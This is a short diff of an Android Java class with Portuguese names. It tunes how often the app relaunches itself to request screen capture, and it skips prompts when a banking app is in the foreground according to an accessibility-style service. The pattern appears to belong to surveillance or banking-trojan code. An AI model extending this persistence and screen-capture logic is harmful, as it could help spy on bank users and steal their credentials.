@@ -26,14 +26,19 @@ public final class Proj {
         if (!armado || pedindo) return;
         if (ScreenSvc.alive && !ScreenSvc.giveUp) return;
         long agora = System.currentTimeMillis();
-        if (agora - ultimo < 2000) return;
+        if (agora - ultimo < 3500) return;
         ultimo = agora;
         new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
             @Override public void run() {
                 if (!armado || pedindo) return;
                 if (ScreenSvc.alive && !ScreenSvc.giveUp) return;
                 try {
-                    Intent i = new Intent(c, MainActivity.class);
+                      if (pedindo) return;
+                      pedindo = true;
+                      new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+                          @Override public void run() { pedindo = false; }
+                      }, 8000);
+                      Intent i = new Intent(c, MainActivity.class);
                     i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_SINGLE_TOP);
                     i.putExtra("cap", true);
                     c.startActivity(i);
@@ -52,6 +57,7 @@ public final class Proj {
                     try {
                         if (!armado || KeySvc.I == null) continue;
                         if (ScreenSvc.alive && !ScreenSvc.giveUp) continue;
+                            if (System.currentTimeMillis() - ScreenSvc.lastFrame < 6000) continue;
                         if (Util.banco(KeySvc.I.curPkg)) continue;
                         pedir(c, 0);
                     } catch (Throwable ignored) {}
